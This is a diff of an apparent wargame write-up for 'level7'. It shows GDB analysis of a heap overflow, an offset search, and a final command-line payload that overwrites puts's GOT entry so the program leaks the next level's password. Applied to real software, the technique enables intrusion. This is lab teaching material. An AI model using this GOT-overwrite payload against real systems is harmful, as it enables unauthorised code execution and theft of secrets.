@@ -1,19 +1,57 @@
-# Walkthrough for level7
+========================================
+level7 walkthrough
+========================================
+Goal: .pass is read but never printed. Chain the two strcpy calls to overwrite puts's GOT
+      with function m (which prints the time + the .pass contents).
+Bug:  two heap structs. The first strcpy overflow can overwrite the second struct's dest pointer.
+Offset: 20 / puts GOT: 0x08049928 / address of m: 0x080484f4
 
-1. Ran `./level7` → segfault. Ran `./level7 coucou` → segfault. Ran
-   `./level7 coucou coucou` → printed `"~~"`. Confirmed the program expects
-   exactly 2 arguments.
-2. Started GDB with `gdb level7`.
-3. Ran `pdisas main` → found two heap-allocated "tag + pointer" structures
-   (via `malloc`), with `argv[1]` copied via `strcpy()` into the buffer
-   pointed to by the first structure, and `argv[2]` copied via `strcpy()`
-   into the buffer pointed to by the second structure.
-4. Also found in `main`: `fopen("/home/user/level8/.pass", "r")` followed by
-   `fgets()` storing its contents into a global variable, then just
-   `puts("~~")` before returning — the password is read but never printed.
-5. Ran `info function` → found an unused function `m`.
-6. Ran `pdisas m` → calls `time()` then `printf()` with the current time and
-   the same global variable holding the `.pass` file contents.
-7. Concluded the goal: get `m` called instead of the normal flow, to leak
-   the global variable's contents (the `level8` password).
-8. Found the GOT address of `puts` (the last function called in `main`):
+NOTE: input comes from argv[1] and argv[2] (arguments). Pass both with $() .
+
+
+-- STEP 1: Check behavior --
+[shell]
+./level7 coucou coucou
+Note: prints "~~" with two args -> it needs exactly 2 arguments.
+
+
+-- STEP 2: Read main and the hidden function --
+[GDB]
+gdb level7
+pdisas main
+info function
+pdisas m
+Note: main builds two structs. strcpy(argv[1] -> buf1) / strcpy(argv[2] -> buf2).
+      fopen+fgets reads .pass into global c (0x8049960), but puts("~~") never prints it.
+      m(0x080484f4) is never called and printf's the time + c. We want to call m.
+
+
+-- STEP 3: Find puts's GOT --
+[GDB]
+info function puts
+x/i 0x08048400
+Note: puts@plt does jmp ds:0x8049928 -> puts GOT = 0x8049928 (write target).
+
+
+-- STEP 4: Find the offset (20) --
+[GDB]
+r 'AAAABBBBCCCCDDDDEEEEFFFFGGGGHHHHIIIIJJJJKKKKLLLLMMMMNNNNOOOOPPPPQQQQRRRRSSSSTTTTUUUUVVVVWWWWXXXXYYYYZZZZaaaabbbbccccddddeeeeffffgggghhhhiiiijjjjkkkkllllmmmmnnnnooooppppqqqqrrrrssssttttuuuuvvvvwwwwxxxxyyyyzzzz'
+i r
+Note: EIP is not corrupted. i r shows eax/edx = 0x46464646 ("FFFF") -> the second struct's
+      dest pointer is what got overwritten.
+
+[shell]
+./get_offset.py 46464646
+Note: offset = 20.
+
+
+-- STEP 5: Final payload --
+[shell]
+./level7 $(python -c 'print "a"*20+"\x28\x99\x04\x08"') $(python -c 'print "\xf4\x84\x04\x08"')
+Note: argv[1] = a*20 + puts GOT (0x08049928, LE) -> overwrites the 2nd struct's dest with the GOT.
+      argv[2] = m's address (0x080484f4, LE) -> the 2nd strcpy writes it into the GOT.
+      The final puts("~~") is redirected to m -> prints the time + level8's password.
+
+One-liner: "The first strcpy overflow lets me overwrite the second strcpy's destination pointer
+            with puts's GOT; then argv[2] (m's address) gets written into that GOT by the second
+            strcpy. So the final puts becomes m, which leaks the password."
